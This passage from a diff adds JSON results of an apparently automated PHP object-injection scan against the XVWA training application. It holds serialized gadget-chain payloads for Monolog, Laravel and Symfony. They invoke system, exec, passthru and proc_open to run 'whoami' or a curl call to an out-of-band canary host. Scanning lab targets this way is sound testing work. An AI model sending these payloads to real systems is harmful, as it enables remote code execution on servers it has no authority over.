+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": false,
+          "oob_kind": null,
+          "payload": "Tzo0MzoiU3ltZm9ueVxDb21wb25lbnRcQ2FjaGVcQWRhcHRlclxBcGN1QWRhcHRlciI6Mzp7czo2NDoiAFN5bWZvbnlcQ29tcG9uZW50XENhY2hlXEFkYXB0ZXJcQWJzdHJhY3RBZGFwdGVyAG1lcmdlQnlMaWZldGltZSI7czo5OiJwcm9jX29wZW4iO3M6NTg6IgBTeW1mb255XENvbXBvbmVudFxDYWNoZVxBZGFwdGVyXEFic3RyYWN0QWRhcHRlcgBuYW1lc3BhY2UiO2E6MDp7fXM6NTc6IgBTeW1mb255XENvbXBvbmVudFxDYWNoZVxBZGFwdGVyXEFic3RyYWN0QWRhcHRlcgBkZWZlcnJlZCI7czo2OiJ3aG9hbWkiO30=",
+          "payload_type": "php_object",
+          "sent_value": "O:43:\"Symfony\\Component\\Cache\\Adapter\\ApcuAdapter\":3:{s:64:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000mergeByLifetime\";s:9:\"proc_open\";s:58:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000namespace\";a:0:{}s:57:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000deferred\";s:6:\"whoami\";}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Monolog/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "system",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "TzozMjoiTW9ub2xvZ1xIYW5kbGVyXFN5c2xvZ1VkcEhhbmRsZXIiOjE6e3M6OToiACoAc29ja2V0IjtPOjI5OiJNb25vbG9nXEhhbmRsZXJcQnVmZmVySGFuZGxlciI6Nzp7czoxMDoiACoAaGFuZGxlciI7cjoyO3M6MTM6IgAqAGJ1ZmZlclNpemUiO2k6LTE7czo5OiIAKgBidWZmZXIiO2E6MTp7aTowO2E6Mjp7aTowO3M6NTE6ImN1cmwgaHR0cDovL2ZhMjE3YTU1NDgyNi5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZuLyI7czo1OiJsZXZlbCI7Tjt9fXM6ODoiACoAbGV2ZWwiO047czoxNDoiACoAaW5pdGlhbGl6ZWQiO2I6MTtzOjE0OiIAKgBidWZmZXJMaW1pdCI7aTotMTtzOjEzOiIAKgBwcm9jZXNzb3JzIjthOjI6e2k6MDtzOjc6ImN1cnJlbnQiO2k6MTtzOjY6InN5c3RlbSI7fX19",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:32:\"Monolog\\Handler\\SyslogUdpHandler\":1:{s:9:\"\u0000*\u0000socket\";O:29:\"Monolog\\Handler\\BufferHandler\":7:{s:10:\"\u0000*\u0000handler\";r:2;s:13:\"\u0000*\u0000bufferSize\";i:-1;s:9:\"\u0000*\u0000buffer\";a:1:{i:0;a:2:{i:0;s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";s:5:\"level\";N;}}s:8:\"\u0000*\u0000level\";N;s:14:\"\u0000*\u0000initialized\";b:1;s:14:\"\u0000*\u0000bufferLimit\";i:-1;s:13:\"\u0000*\u0000processors\";a:2:{i:0;s:7:\"current\";i:1;s:6:\"system\";}}}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Monolog/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "exec",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "TzozMjoiTW9ub2xvZ1xIYW5kbGVyXFN5c2xvZ1VkcEhhbmRsZXIiOjE6e3M6OToiACoAc29ja2V0IjtPOjI5OiJNb25vbG9nXEhhbmRsZXJcQnVmZmVySGFuZGxlciI6Nzp7czoxMDoiACoAaGFuZGxlciI7cjoyO3M6MTM6IgAqAGJ1ZmZlclNpemUiO2k6LTE7czo5OiIAKgBidWZmZXIiO2E6MTp7aTowO2E6Mjp7aTowO3M6NTE6ImN1cmwgaHR0cDovL2ZhMjE3YTU1NDgyNi5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZuLyI7czo1OiJsZXZlbCI7Tjt9fXM6ODoiACoAbGV2ZWwiO047czoxNDoiACoAaW5pdGlhbGl6ZWQiO2I6MTtzOjE0OiIAKgBidWZmZXJMaW1pdCI7aTotMTtzOjEzOiIAKgBwcm9jZXNzb3JzIjthOjI6e2k6MDtzOjc6ImN1cnJlbnQiO2k6MTtzOjQ6ImV4ZWMiO319fQ==",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:32:\"Monolog\\Handler\\SyslogUdpHandler\":1:{s:9:\"\u0000*\u0000socket\";O:29:\"Monolog\\Handler\\BufferHandler\":7:{s:10:\"\u0000*\u0000handler\";r:2;s:13:\"\u0000*\u0000bufferSize\";i:-1;s:9:\"\u0000*\u0000buffer\";a:1:{i:0;a:2:{i:0;s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";s:5:\"level\";N;}}s:8:\"\u0000*\u0000level\";N;s:14:\"\u0000*\u0000initialized\";b:1;s:14:\"\u0000*\u0000bufferLimit\";i:-1;s:13:\"\u0000*\u0000processors\";a:2:{i:0;s:7:\"current\";i:1;s:4:\"exec\";}}}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Monolog/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "passthru",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "TzozMjoiTW9ub2xvZ1xIYW5kbGVyXFN5c2xvZ1VkcEhhbmRsZXIiOjE6e3M6OToiACoAc29ja2V0IjtPOjI5OiJNb25vbG9nXEhhbmRsZXJcQnVmZmVySGFuZGxlciI6Nzp7czoxMDoiACoAaGFuZGxlciI7cjoyO3M6MTM6IgAqAGJ1ZmZlclNpemUiO2k6LTE7czo5OiIAKgBidWZmZXIiO2E6MTp7aTowO2E6Mjp7aTowO3M6NTE6ImN1cmwgaHR0cDovL2ZhMjE3YTU1NDgyNi5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZuLyI7czo1OiJsZXZlbCI7Tjt9fXM6ODoiACoAbGV2ZWwiO047czoxNDoiACoAaW5pdGlhbGl6ZWQiO2I6MTtzOjE0OiIAKgBidWZmZXJMaW1pdCI7aTotMTtzOjEzOiIAKgBwcm9jZXNzb3JzIjthOjI6e2k6MDtzOjc6ImN1cnJlbnQiO2k6MTtzOjg6InBhc3N0aHJ1Ijt9fX0=",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:32:\"Monolog\\Handler\\SyslogUdpHandler\":1:{s:9:\"\u0000*\u0000socket\";O:29:\"Monolog\\Handler\\BufferHandler\":7:{s:10:\"\u0000*\u0000handler\";r:2;s:13:\"\u0000*\u0000bufferSize\";i:-1;s:9:\"\u0000*\u0000buffer\";a:1:{i:0;a:2:{i:0;s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";s:5:\"level\";N;}}s:8:\"\u0000*\u0000level\";N;s:14:\"\u0000*\u0000initialized\";b:1;s:14:\"\u0000*\u0000bufferLimit\";i:-1;s:13:\"\u0000*\u0000processors\";a:2:{i:0;s:7:\"current\";i:1;s:8:\"passthru\";}}}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Laravel/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "system",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "Tzo0MDoiSWxsdW1pbmF0ZVxCcm9hZGNhc3RpbmdcUGVuZGluZ0Jyb2FkY2FzdCI6Mjp7czo5OiIAKgBldmVudHMiO086MTU6IkZha2VyXEdlbmVyYXRvciI6MTp7czoxMzoiACoAZm9ybWF0dGVycyI7YToxOntzOjg6ImRpc3BhdGNoIjtzOjY6InN5c3RlbSI7fX1zOjg6IgAqAGV2ZW50IjtzOjUxOiJjdXJsIGh0dHA6Ly9mYTIxN2E1NTQ4MjYub29iLmV0aGljcXVvY3RoZXNpcy5pZC52bi8iO30=",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:40:\"Illuminate\\Broadcasting\\PendingBroadcast\":2:{s:9:\"\u0000*\u0000events\";O:15:\"Faker\\Generator\":1:{s:13:\"\u0000*\u0000formatters\";a:1:{s:8:\"dispatch\";s:6:\"system\";}}s:8:\"\u0000*\u0000event\";s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Laravel/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "exec",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "Tzo0MDoiSWxsdW1pbmF0ZVxCcm9hZGNhc3RpbmdcUGVuZGluZ0Jyb2FkY2FzdCI6Mjp7czo5OiIAKgBldmVudHMiO086MTU6IkZha2VyXEdlbmVyYXRvciI6MTp7czoxMzoiACoAZm9ybWF0dGVycyI7YToxOntzOjg6ImRpc3BhdGNoIjtzOjQ6ImV4ZWMiO319czo4OiIAKgBldmVudCI7czo1MToiY3VybCBodHRwOi8vZmEyMTdhNTU0ODI2Lm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4vIjt9",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:40:\"Illuminate\\Broadcasting\\PendingBroadcast\":2:{s:9:\"\u0000*\u0000events\";O:15:\"Faker\\Generator\":1:{s:13:\"\u0000*\u0000formatters\";a:1:{s:8:\"dispatch\";s:4:\"exec\";}}s:8:\"\u0000*\u0000event\";s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Laravel/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": "passthru",
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "Tzo0MDoiSWxsdW1pbmF0ZVxCcm9hZGNhc3RpbmdcUGVuZGluZ0Jyb2FkY2FzdCI6Mjp7czo5OiIAKgBldmVudHMiO086MTU6IkZha2VyXEdlbmVyYXRvciI6MTp7czoxMzoiACoAZm9ybWF0dGVycyI7YToxOntzOjg6ImRpc3BhdGNoIjtzOjg6InBhc3N0aHJ1Ijt9fXM6ODoiACoAZXZlbnQiO3M6NTE6ImN1cmwgaHR0cDovL2ZhMjE3YTU1NDgyNi5vb2IuZXRoaWNxdW9jdGhlc2lzLmlkLnZuLyI7fQ==",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:40:\"Illuminate\\Broadcasting\\PendingBroadcast\":2:{s:9:\"\u0000*\u0000events\";O:15:\"Faker\\Generator\":1:{s:13:\"\u0000*\u0000formatters\";a:1:{s:8:\"dispatch\";s:8:\"passthru\";}}s:8:\"\u0000*\u0000event\";s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";}",
+          "signal": "weak"
+        },
+        {
+          "baseline": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8772,
+            "status": 200
+          },
+          "chain": "Symfony/RCE1",
+          "command": "curl http://fa217a554826.oob.ethicquocthesis.id.vn/",
+          "function": null,
+          "indicators": [
+            "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+          ],
+          "mutated": {
+            "body_sample": "<!DOCTYPE html>\r\n<html lang=\"en\">\r\n\r\n<head>\r\n\r\n    <meta charset=\"utf-8\">\r\n    <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\r\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\r\n    <meta name=\"description\" content=\"\">\r\n    <meta name=\"author\" content=\"\">\r\n\r\n    <title>XVWA - Xtreme Vulnerable Web Application </title>\r\n\r\n    <!-- Bootstrap Core CSS -->\r\n    <link href=\"../../css/bootstrap.min.css\" rel=\"stylesheet\">\r\n\r\n    <!-- Custom CSS -->\r\n    <link href=\"../../css/shop-item.css\" rel=\"stylesheet\">\r\n\r\n    <!-- HTML5 Shim and Respond.js IE8 support of HTML5 elements and media queries -->\r\n    <!-- WARNING: Respond.js doesn't work if you view the page via file:// -->\r\n    <!--[if lt IE 9]>\r\n        <script src=\"https://oss.maxcdn.com/libs/html5shiv/3.7.0/html5",
+            "length": 8727,
+            "status": 200
+          },
+          "oob_canary": true,
+          "oob_kind": "exec",
+          "payload": "Tzo0MzoiU3ltZm9ueVxDb21wb25lbnRcQ2FjaGVcQWRhcHRlclxBcGN1QWRhcHRlciI6Mzp7czo2NDoiAFN5bWZvbnlcQ29tcG9uZW50XENhY2hlXEFkYXB0ZXJcQWJzdHJhY3RBZGFwdGVyAG1lcmdlQnlMaWZldGltZSI7czo5OiJwcm9jX29wZW4iO3M6NTg6IgBTeW1mb255XENvbXBvbmVudFxDYWNoZVxBZGFwdGVyXEFic3RyYWN0QWRhcHRlcgBuYW1lc3BhY2UiO2E6MDp7fXM6NTc6IgBTeW1mb255XENvbXBvbmVudFxDYWNoZVxBZGFwdGVyXEFic3RyYWN0QWRhcHRlcgBkZWZlcnJlZCI7czo1MToiY3VybCBodHRwOi8vZmEyMTdhNTU0ODI2Lm9vYi5ldGhpY3F1b2N0aGVzaXMuaWQudm4vIjt9",
+          "payload_type": "php_object_oob",
+          "sent_value": "O:43:\"Symfony\\Component\\Cache\\Adapter\\ApcuAdapter\":3:{s:64:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000mergeByLifetime\";s:9:\"proc_open\";s:58:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000namespace\";a:0:{}s:57:\"\u0000Symfony\\Component\\Cache\\Adapter\\AbstractAdapter\u0000deferred\";s:51:\"curl http://fa217a554826.oob.ethicquocthesis.id.vn/\";}",
+          "signal": "weak"
+        }
+      ],
+      "confidence": "Medium",
+      "evidence": "dynamic-weak",
+      "exploit_type": "PHP Object Injection — Unknown Gadget",
+      "indicators": [
+        "Error/exception keywords ['unserialize()'] present in BOTH baseline and mutated responses — a constant endpoint error, not triggered by this mutation (no mutation-induced signal — weak)"
+      ],
+      "location": "url_param",
+      "method": "GET",
+      "mutations_count": 16,
+      "name": "r",
+      "normalized": [
+        "a:2:{i:0;s:4:\"XVWA\";i:1;s:33:\"Xtreme Vulnerable Web Application\";}"
+      ],
